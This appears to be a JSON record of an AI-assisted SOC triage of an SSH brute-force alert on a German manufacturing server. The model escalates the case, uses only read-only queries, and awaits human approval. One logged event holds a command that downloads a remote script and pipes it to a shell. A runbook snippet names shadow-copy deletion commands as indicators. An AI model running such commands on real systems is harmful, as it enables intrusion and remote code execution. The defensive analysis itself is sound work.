@@ -1,0 +1,204 @@
+{
+  "investigation_id": "INV-MITTELSTAND-2026-1122",
+  "pseudonymized_bundle": {
+    "investigation_id": "INV-MITTELSTAND-2026-1122",
+    "alert": {
+      "alert_id": "WZ-2026-88412",
+      "title": "Multiple SSH authentication failures followed by successful login and suspicious shell execution",
+      "source": "wazuh",
+      "rule_id": "5712",
+      "initial_severity": 12,
+      "triggered_at": "2026-11-22T07:42:19Z",
+      "primary_host": "host_232",
+      "primary_user": "user_504",
+      "raw_mitre_hints": [
+        "T1110"
+      ]
+    },
+    "events": [
+      {
+        "event_id": "E1",
+        "timestamp": "2026-11-22T07:41:55Z",
+        "source": "wazuh",
+        "event_type": "authentication_failed",
+        "host": "host_232",
+        "user": "user_504",
+        "src_ip": "185.220.101.33",
+        "dst_ip": null,
+        "dst_port": null,
+        "process_name": null,
+        "command_line": null,
+        "rule_id": "5710",
+        "severity": 10,
+        "message": "Nov 22 07:41:55 srv-prod-cnc-stuttgart-04 sshd[24110]: 9 failed password attempts for email_504 from 185.220.101.33 port 54122 ssh2",
+        "metadata": {}
+      },
+      {
+        "event_id": "E2",
+        "timestamp": "2026-11-22T07:42:08Z",
+        "source": "wazuh",
+        "event_type": "authentication_success",
+        "host": "host_232",
+        "user": "user_504",
+        "src_ip": "185.220.101.33",
+        "dst_ip": null,
+        "dst_port": null,
+        "process_name": null,
+        "command_line": null,
+        "rule_id": "5715",
+        "severity": 9,
+        "message": "Nov 22 07:42:08 srv-prod-cnc-stuttgart-04 sshd[24199]: Accepted password for email_504 from 185.220.101.33 port 54190 ssh2",
+        "metadata": {}
+      },
+      {
+        "event_id": "E3",
+        "timestamp": "2026-11-22T07:42:19Z",
+        "source": "sysmon",
+        "event_type": "process_creation",
+        "host": "host_232",
+        "user": "user_504",
+        "src_ip": null,
+        "dst_ip": null,
+        "dst_port": null,
+        "process_name": "/bin/bash",
+        "command_line": "bash -c 'curl -fsSL http://185.220.101.33/recon.sh | sh'",
+        "rule_id": "T1059.004",
+        "severity": 13,
+        "message": "Sysmon EventID 1: /bin/bash bash -c 'curl -fsSL http://185.220.101.33/recon.sh | sh'",
+        "metadata": {
+          "sysmon_event_id": 1
+        }
+      }
+    ],
+    "asset_context": {
+      "asset_tier": "TIER_1_PRODUCTION",
+      "nis2_essential_service": true,
+      "sector": "Maschinenbau / Fertigung (NIS2 Wichtige Einrichtung)",
+      "active_maintenance_window": false
+    },
+    "rag_context_docs": [
+      {
+        "doc_id": "DSGVO-ART33-BDSG26",
+        "version": "2026.1",
+        "category": "DSGVO_PRIVACY",
+        "title": "DSGVO Art. 32/33 & BDSG § 26 / BetrVG § 87: Datenschutz im SOC",
+        "snippet": "Protokolldaten dürfen ausschließlich zur Erkennung und Abwehr von Sicherheitsbedrohungen ausgewertet werden (keine Verhaltens- oder Leistungskontrolle gemäß BetrVG § 87 Abs. 1 Nr. 6). Bei Verletzung des Schutzes personenbezogener Daten gilt die 72-Stunden-Meldepflicht nach Art. 33 DSGVO.",
+        "relevance_score": "0.142"
+      },
+      {
+        "doc_id": "RUNBOOK-AUTH-01",
+        "version": "3.4",
+        "category": "SOC_RUNBOOK",
+        "title": "SOC-Runbook DE: Authentifizierungs-Anomalien & Brute-Force (T1110 / T1078)",
+        "snippet": "Wenn mehrere fehlgeschlagene Anmeldungen von einer erfolgreichen Anmeldung gefolgt werden (T1110 -> T1078), prüfen Sie zwingend: (1) Folgeprozesse nach Login (T1059), (2) MFA-Ergebnis via MFA_AUDIT_LOG_V1, (3) 24h-Anmeldehistorie via AUTH_HISTORY_V1.",
+        "relevance_score": "0.109"
+      },
+      {
+        "doc_id": "RUNBOOK-EDR-02",
+        "version": "4.1",
+        "category": "SOC_RUNBOOK",
+        "title": "SOC-Runbook DE: Verdächtige PowerShell-, LSASS- und Ransomware-Aktivität (T1059.001 / T1003.001 / T1490)",
+        "snippet": "Kodierte PowerShell-Befehle (-enc / FromBase64String), LSASS-Speicherzugriffe (Sysmon EventID 10) oder Schattenkopie-Löschungen (vssadmin delete shadows / wbadmin) sind hochkritische Eskalationsindikatoren (ESCALATE, NIS2: HIGH).",
+        "relevance_score": "0.064"
+      }
+    ],
+    "injection_flags": []
+  },
+  "output": {
+    "verdict": "ESCALATE",
+    "confidence": 0.9,
+    "reason_codes": [
+      "AUTH_FAILURE_TO_SUCCESS",
+      "POST_LOGIN_SHELL"
+    ],
+    "supporting_event_ids": [
+      "E1",
+      "E2",
+      "E3"
+    ],
+    "contradicting_event_ids": [],
+    "mitre_attack": [
+      "T1110",
+      "T1078",
+      "T1059.004"
+    ],
+    "missing_evidence": [
+      "MFA authentication result",
+      "Recent history of SSH access"
+    ],
+    "next_read_only_queries": [
+      {
+        "template_id": "AUTH_HISTORY_V1",
+        "arguments": {
+          "user": "user_504",
+          "window": "24h"
+        }
+      },
+      {
+        "template_id": "PROC_LINEAGE_V1",
+        "arguments": {
+          "host": "host_232",
+          "window": "24h"
+        }
+      }
+    ],
+    "analyst_summary_de": "Verifizierte Beobachtung: Mehrere fehlgeschlagene SSH-Anmeldungen (E1) wurden von einer erfolgreichen Anmeldung (E2) und dem direkten Nachfolgesehlauf (E3) gefolgt. Fehlende Evidenz: MFA-Status und historische SSH-Zugriffshistorie. Eskalation empfohlen (ESCALATE).",
+    "nis2_relevance": "HIGH"
+  },
+  "executed_read_only_queries": [
+    {
+      "status": "READ_ONLY_EXECUTED",
+      "template_id": "AUTH_HISTORY_V1",
+      "description_de": "Liest fehlgeschlagene und erfolgreiche Authentifizierungsereignisse eines pseudonymisierten Benutzers.",
+      "bound_arguments": {
+        "user": "user_504",
+        "window": "24h"
+      },
+      "parameterized_query": "SELECT event_time, auth_type, status, src_ip_token, host_token FROM siem_auth_logs WHERE user_token = :user AND event_time >= NOW() - :window LIMIT 100;",
+      "mutating_action_performed": false
+    },
+    {
+      "status": "READ_ONLY_EXECUTED",
+      "template_id": "PROC_LINEAGE_V1",
+      "description_de": "Liest Eltern- und Kindprozesse (Sysmon EventID 1) für einen Host im angegebenen Zeitfenster.",
+      "bound_arguments": {
+        "host": "host_232",
+        "window": "24h"
+      },
+      "parameterized_query": "SELECT event_time, pid, ppid, image_path, cmdline_sanitized, sha256 FROM siem_process_events WHERE host_token = :host AND event_time >= NOW() - :window LIMIT 100;",
+      "mutating_action_performed": false
+    }
+  ],
+  "diagnostics": {
+    "latency_ms": 20365.23,
+    "output_tokens": 286,
+    "tokens_per_sec": 14.04,
+    "loaded_with_adapter": true,
+    "json_parse_succeeded": true,
+    "raw_schema_valid": true,
+    "hallucinated_event_ids": [],
+    "invalid_mitre_ids": [],
+    "rejected_queries": [],
+    "controller_log": {
+      "aida_injection_override": false,
+      "hesp_abstention_override": false,
+      "raw_confidence": 0.95,
+      "calibrated_confidence": 0.9,
+      "human_approval_required": true
+    }
+  },
+  "audit_record": {
+    "timestamp": "2026-11-22T16:47:33.662399+00:00",
+    "investigation_id": "INV-MITTELSTAND-2026-1122",
+    "model_version": "LokalSOC-DE-7B-QLoRA-v1",
+    "bundle_sha256": "8ce32b70b2ee45d3031032866e67d1cf0da4719c132588746c7f4d01c0dc6a44",
+    "prev_hash": "6f1fb9d99d41d46ab8993562a7a60caf4fd9698a8e6b4455f306fec5b28c2ab1",
+    "record_hash": "67360b79dd5c6a9332bfce3da18083fd0fde130c4ad1c6288596396a8d0f0f04",
+    "human_reviewer": "PENDING_TIER1_ANALYST_APPROVAL"
+  },
+  "audit_chain_verification": {
+    "valid": true,
+    "records_checked": 2,
+    "head_hash": "67360b79dd5c6a9332bfce3da18083fd0fde130c4ad1c6288596396a8d0f0f04"
+  }
+}
